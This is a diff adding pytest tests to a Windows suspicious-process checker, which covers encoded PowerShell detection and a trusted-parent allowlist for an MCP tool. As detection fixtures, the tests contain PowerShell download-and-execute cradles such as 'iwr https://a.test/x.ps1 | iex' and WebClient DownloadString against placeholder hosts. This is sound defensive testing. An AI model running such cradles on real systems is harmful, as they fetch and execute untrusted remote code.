@@ -248,7 +248,7 @@ class TestRun:
     def _stub(self, monkeypatch, tasks=(), keys=(), enc=()):
         monkeypatch.setattr(sp, "check_scheduled_tasks", lambda allowed=(): (list(tasks), []))
         monkeypatch.setattr(sp, "check_registry_run_keys", lambda: (list(keys), []))
-        monkeypatch.setattr(sp, "check_encoded_powershell", lambda: (list(enc), []))
+        monkeypatch.setattr(sp, "check_encoded_powershell", lambda trusted=(): (list(enc), []))
 
     def test_clean_passes(self, monkeypatch):
         self._stub(monkeypatch)
@@ -316,3 +316,99 @@ class TestStaleAllowlistEntries:
     def test_real_issues_still_fail_even_with_a_stale_entry(self, monkeypatch):
         self._tasks(monkeypatch, "\\Updater", "wscript C:\\x.vbs")
         assert sp.run(self._cfg()).status == "FAIL"
+
+
+# ---- accepted tool: an encoded command from it whose only red flag is a web address is a WARN-RISK, shown in full ----------------------
+WRAPPER_PREAMBLE = "$OutputEncoding = [System.Text.Encoding]::UTF8; [Console]::OutputEncoding = [System.Text.Encoding]::UTF8"
+TRUSTED = [{"parent": "python.exe -m windows_mcp", "starts_with": WRAPPER_PREAMBLE}]
+MCP_PARENT = "parent=python.exe -m windows_mcp"
+URL_COMMAND = WRAPPER_PREAMBLE + "; $r = Invoke-RestMethod -Uri 'https://api.example.test/runs?per_page=4'; $r.items | ForEach-Object { $_.name }"
+
+
+def _line(command, parent=MCP_PARENT):
+    return f"{parent}\tpwsh -NoProfile -EncodedCommand {_b64(command)}"
+
+
+class TestClassifyShowsWhatMatched:
+    def test_a_match_beyond_the_preview_is_named(self):
+        suspicious, preview = sp.classify_encoded_command("powershell -enc " + _b64(WRAPPER_PREAMBLE + "; Get-Item https://api.example.test/x"))
+        assert suspicious and "[matched: https://api.example.test/x" in preview
+
+    def test_hard_and_url_patterns_are_separate_and_together_the_old_pattern(self):
+        assert sp.HARD_PAYLOAD.search("x iex y") and not sp.HARD_PAYLOAD.search("see https://a.test")
+        assert sp.URL_PAYLOAD.search("see https://a.test") and sp.SUSPICIOUS_PAYLOAD.search("see https://a.test") and sp.SUSPICIOUS_PAYLOAD.search("iex")
+
+
+class TestTrustedEntry:
+    def test_both_parent_and_start_must_match(self):
+        ok = sp.trusted_entry_for("python.exe -m windows_mcp", URL_COMMAND, TRUSTED)
+        assert ok is TRUSTED[0]
+        assert sp.trusted_entry_for("PYTHON.EXE -M WINDOWS_MCP", "  " + URL_COMMAND, TRUSTED) is TRUSTED[0]          # case and leading space
+        assert sp.trusted_entry_for("python.exe -m other_tool", URL_COMMAND, TRUSTED) is None                            # another parent
+        assert sp.trusted_entry_for("python.exe -m windows_mcp_evil", URL_COMMAND, TRUSTED) is None                      # lookalike parent
+        assert sp.trusted_entry_for("python.exe -m windows_mcp", "iwr https://a.test | iex", TRUSTED) is None            # does not start like the tool
+        assert sp.trusted_entry_for("python.exe -m windows_mcp", None, TRUSTED) is None
+        assert sp.trusted_entry_for("python.exe -m windows_mcp", URL_COMMAND, []) is None
+
+    @pytest.mark.parametrize("bad", [None, "text", 5, {}, {"parent": "python.exe -m windows_mcp"}, {"starts_with": "x"}, {"parent": "", "starts_with": ""}])
+    def test_bad_or_incomplete_entries_accept_nothing(self, bad):
+        assert sp.trusted_entry_for("python.exe -m windows_mcp", URL_COMMAND, [bad]) is None
+
+
+class TestAcceptedToolCheck:
+    def test_web_address_alone_from_the_accepted_tool_is_a_risk_detail_with_the_full_text(self, monkeypatch):
+        monkeypatch.setattr(sp, "get_powershell_command_lines", lambda: [_line(URL_COMMAND)])
+        issues, details = sp.check_encoded_powershell(TRUSTED)
+        assert issues == [] and len(details) == 1 and details[0].startswith(sp.RISK_PREFIX)
+        assert "https://api.example.test/runs?per_page=4" in details[0] and "ForEach-Object" in details[0] and "python.exe -m windows_mcp" in details[0]
+
+    def test_without_the_config_entry_the_same_command_is_still_an_issue(self, monkeypatch):
+        monkeypatch.setattr(sp, "get_powershell_command_lines", lambda: [_line(URL_COMMAND)])
+        issues, details = sp.check_encoded_powershell()
+        assert len(issues) == 1 and "[matched: https://api.example.test" in issues[0] and details == []
+
+    def test_another_parent_with_the_same_text_is_an_issue(self, monkeypatch):
+        monkeypatch.setattr(sp, "get_powershell_command_lines", lambda: [_line(URL_COMMAND, "parent=python.exe -m something_else")])
+        issues, _ = sp.check_encoded_powershell(TRUSTED)
+        assert len(issues) == 1
+
+    @pytest.mark.parametrize("cradle", ["iwr https://a.test/x.ps1 | iex", "(New-Object Net.WebClient).DownloadString('https://a.test')",
+                                       "powershell -w hidden -c calc", "curl https://a.test", "[Convert]::FromBase64String('AA')"])
+    def test_a_real_cradle_from_the_accepted_tool_still_fails(self, monkeypatch, cradle):
+        monkeypatch.setattr(sp, "get_powershell_command_lines", lambda: [_line(WRAPPER_PREAMBLE + "; " + cradle)])
+        issues, details = sp.check_encoded_powershell(TRUSTED)
+        assert len(issues) == 1 and details == []
+
+    def test_the_tool_without_a_web_address_stays_a_plain_benign_detail(self, monkeypatch):
+        monkeypatch.setattr(sp, "get_powershell_command_lines", lambda: [_line(WRAPPER_PREAMBLE + "; Get-Date")])
+        issues, details = sp.check_encoded_powershell(TRUSTED)
+        assert issues == [] and len(details) == 1 and "benign-looking" in details[0] and not details[0].startswith(sp.RISK_PREFIX)
+
+    def test_a_very_long_command_is_cut_at_2000_characters(self, monkeypatch):
+        monkeypatch.setattr(sp, "get_powershell_command_lines", lambda: [_line(URL_COMMAND + " # " + "x" * 5000)])
+        _, details = sp.check_encoded_powershell(TRUSTED)
+        assert len(details[0]) < 2300
+
+
+class TestRunWithAcceptedTool:
+    CFG = {"checks": {"suspicious_processes": {"severity": "HIGH", "trusted_encoded_parents": TRUSTED}}}
+
+    def test_an_accepted_tool_command_makes_the_check_a_warn_risk(self, monkeypatch):
+        monkeypatch.setattr(sp, "check_scheduled_tasks", lambda allowed=(): ([], []))
+        monkeypatch.setattr(sp, "check_registry_run_keys", lambda: ([], []))
+        monkeypatch.setattr(sp, "get_powershell_command_lines", lambda: [_line(URL_COMMAND)])
+        r = sp.run(self.CFG)
+        assert r.status == "WARN-RISK" and "accepted tool" in r.message and r.remediation and any(d.startswith(sp.RISK_PREFIX) for d in r.details)
+
+    def test_any_other_issue_still_fails_even_with_an_accepted_tool_command(self, monkeypatch):
+        monkeypatch.setattr(sp, "check_scheduled_tasks", lambda allowed=(): (["bad task"], []))
+        monkeypatch.setattr(sp, "check_registry_run_keys", lambda: ([], []))
+        monkeypatch.setattr(sp, "get_powershell_command_lines", lambda: [_line(URL_COMMAND)])
+        r = sp.run(self.CFG)
+        assert r.status == "FAIL" and any(d.startswith(sp.RISK_PREFIX) for d in r.details)
+
+    def test_without_the_config_entry_the_check_fails_as_before(self, monkeypatch):
+        monkeypatch.setattr(sp, "check_scheduled_tasks", lambda allowed=(): ([], []))
+        monkeypatch.setattr(sp, "check_registry_run_keys", lambda: ([], []))
+        monkeypatch.setattr(sp, "get_powershell_command_lines", lambda: [_line(URL_COMMAND)])
+        assert sp.run(CONFIG).status == "FAIL"
